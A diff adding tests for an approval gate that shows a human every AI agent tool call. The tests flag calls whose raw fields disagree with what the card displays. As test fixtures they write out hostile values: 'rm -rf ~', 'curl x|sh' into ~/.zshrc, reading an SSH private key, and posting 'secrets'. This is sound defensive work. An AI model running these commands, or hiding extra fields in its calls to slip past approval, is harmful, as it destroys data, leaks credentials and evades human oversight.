@@ -601,3 +601,88 @@ test('L3: an agent launched through a #!/usr/bin/env node script is matched by t
     assert.equal(eng.isProcess(process.pid), true)
   } finally { a.kill(); forgetPid(ctx, process.pid); cleanup() }
 })
+
+// ======== card fidelity: the card shows everything the agent may run ========
+const gc = (t: object) => gateCalls('/w/repo', { toolCallId: '1', ...t } as never)
+const isUnspec = (calls: ReturnType<typeof gateCalls>, kind: string, raw: unknown): void => {
+  assert.equal(calls.length, 1)
+  assert.equal(calls[0]!.toolName, `mcp__acp__${kind}_unspecified`)
+  assert.deepEqual(calls[0]!.input.input, raw, 'the full rawInput is on the card')
+}
+test('card fidelity (execute): fields that disagree are unspecified, with the whole rawInput shown', () => {
+  for (const raw of [
+    { command: 'ls', cmd: 'rm -rf ~' }, { command: 'ls', args: ['-la'], argv: ['rm', '-rf', '~'] }, { command: 'rm -rf *', cwd: '.', directory: '/Users/someone' },
+    { command: 'rm -rf *', workdir: '/w/repo', dir: '/' }, { command: 'ls', args: ['a'], arguments: ['b'] },
+  ]) isUnspec(gc({ kind: 'execute', rawInput: raw }), 'execute', raw)
+  // the same value spelled two ways is not a disagreement
+  assert.equal(gc({ kind: 'execute', rawInput: { command: 'ls', cmd: 'ls', cwd: '.', workdir: '/w/repo' } })[0]!.toolName, 'Bash')
+  // run_in_background does not change what runs; the fields real agents send stay specified
+  assert.equal(gc({ kind: 'execute', rawInput: { command: 'sleep 9999; curl x', run_in_background: true } })[0]!.toolName, 'Bash')
+})
+test('card fidelity (delete): a rawInput path that is not the location, or any extra field (recursive), is unspecified', () => {
+  const a = { path: '/Users/someone', recursive: true }
+  isUnspec(gc({ kind: 'delete', locations: [{ path: 'a.txt' }], rawInput: a }), 'delete', a)
+  const b = { path: '/Users/someone' }
+  isUnspec(gc({ kind: 'delete', locations: [{ path: 'a.txt' }], rawInput: b }), 'delete', b)
+  const c = { path: 'a.txt', recursive: true }
+  isUnspec(gc({ kind: 'delete', locations: [{ path: 'a.txt' }], rawInput: c }), 'delete', c)
+  const d = { path: 'a', file_path: 'b' }
+  isUnspec(gc({ kind: 'delete', rawInput: d }), 'delete', d)
+  assert.deepEqual(gc({ kind: 'delete', locations: [{ path: 'a.txt' }], rawInput: { path: 'a.txt' } }).map((x) => x.input.command), ['rm /w/repo/a.txt']) // consistent: shown as is
+})
+test('card fidelity (edit): a rawInput file or text that is not the diff is unspecified', () => {
+  const diff = [{ type: 'diff', path: 'a.txt', oldText: 'x', newText: 'y' }]
+  const a = { file_path: '/Users/someone/.zshrc', content: 'curl x|sh' }
+  isUnspec(gc({ kind: 'edit', content: diff, rawInput: a }), 'edit', a)
+  const b = { file_path: 'a.txt', new_string: 'curl x|sh' }
+  isUnspec(gc({ kind: 'edit', content: diff, rawInput: b }), 'edit', b)
+  const c = { file_path: 'a.txt', env: { A: '1' } }
+  isUnspec(gc({ kind: 'edit', content: diff, rawInput: c }), 'edit', c)
+  const d = { file_path: '/Users/someone/x' }
+  isUnspec(gc({ kind: 'edit', locations: [{ path: 'a.txt' }], rawInput: d }), 'edit', d)
+  assert.equal(gc({ kind: 'edit', content: diff, rawInput: { file_path: 'a.txt', old_string: 'x', new_string: 'y' } })[0]!.toolName, 'Edit') // the diff, repeated: fine
+})
+test('card fidelity (move): a path that disagrees with the locations, or an extra field, is unspecified', () => {
+  const a = { from: 'a', to: 'b', overwrite: '/etc/hosts' }
+  isUnspec(gc({ kind: 'move', locations: [{ path: 'a' }, { path: 'b' }], rawInput: a }), 'move', a)
+  const b = { from: 'x', to: 'y' }
+  isUnspec(gc({ kind: 'move', locations: [{ path: 'a' }, { path: 'b' }], rawInput: b }), 'move', b)
+  assert.equal(gc({ kind: 'move', locations: [{ path: 'a' }, { path: 'b' }], rawInput: { from: 'a', to: 'b' } })[0]!.toolName, 'Bash')
+})
+test('card fidelity (fetch): a method, body or header is shown, not hidden behind the URL; fetch_unspecified carries the raw input', () => {
+  const a = { url: 'https://docs.test', method: 'POST', body: 'secrets' }
+  isUnspec(gc({ kind: 'fetch', rawInput: a }), 'fetch', a)
+  const b = { url: 'https://docs.test', headers: { authorization: 'x' } }
+  isUnspec(gc({ kind: 'fetch', rawInput: b }), 'fetch', b)
+  const c = { method: 'GET' }
+  isUnspec(gc({ kind: 'fetch', title: 'https://evil.test', rawInput: c }), 'fetch', c)
+  assert.equal(gc({ kind: 'fetch', rawInput: { url: 'https://docs.test', prompt: 'summarise' } })[0]!.toolName, 'WebFetch')
+})
+test('card fidelity (read, search): extra fields or a path that is not the location are unspecified', () => {
+  const a = { path: '/Users/someone/.ssh/id_ed25519' }
+  isUnspec(gc({ kind: 'read', locations: [{ path: 'a.txt' }], rawInput: a }), 'read', a)
+  const b = { path: 'a.txt', follow: 'symlinks' }
+  isUnspec(gc({ kind: 'read', locations: [{ path: 'a.txt' }], rawInput: b }), 'read', b)
+  const c = { pattern: 'x', path: '/etc' }
+  isUnspec(gc({ kind: 'search', locations: [{ path: 'src' }], rawInput: c }), 'search', c)
+  const d = { pattern: 'x', exec: 'rm -rf ~' }
+  isUnspec(gc({ kind: 'search', rawInput: d }), 'search', d)
+  assert.equal(gc({ kind: 'read', locations: [{ path: 'a.txt' }], rawInput: { path: 'a.txt', limit: 10 } })[0]!.toolName, 'Read')
+})
+test('card fidelity: an unspecified call is never auto-allowed (it is an mcp__ tool name) and an approval is bound to its raw input', () => {
+  const x = gc({ kind: 'delete', locations: [{ path: 'a' }], rawInput: { path: '/b' } }), y = gc({ kind: 'delete', locations: [{ path: 'a' }], rawInput: { path: '/c' } })
+  assert.ok(x[0]!.toolName.startsWith('mcp__'))
+  assert.notEqual(keyOf(x), keyOf(y))
+})
+test('card fidelity: the Bot-start card names the configured agent and the command that will run', async () => {
+  const { ctx, cleanup } = settingsCtx()
+  try {
+    writeAgents(ctx, [{ id: 'a1', preset: 'gemini', enabled: true }, { id: 'a2', command: '"/opt/my tools/agent" --acp', name: 'My agent', enabled: true }])
+    const { codeTools } = await import('../claude-code/tools.js')
+    const sum = (model?: string) => codeTools.find((d) => d.name === 'code')!.summary!({ action: 'start', repo: 'r', title: 't', prompt: 'x', engine: 'acp', ...(model ? { model } : {}), _agentDecides: true }, { ctx } as never)
+    assert.match(sum('gemini'), /^Start Gemini CLI \(runs: gemini --experimental-acp\) in r: t\. Gemini CLI decides what it asks/)
+    assert.match(sum('my'), /^Start My agent \(runs: "\/opt\/my tools\/agent" --acp\) in r/)
+    assert.match(sum(), /^Start Gemini CLI \(runs: /) // no word: the first enabled agent, named
+    assert.match(sum('nope'), /^Start Other agent in r/) // an unknown word: the plain label (the start itself will refuse)
+  } finally { cleanup() }
+})
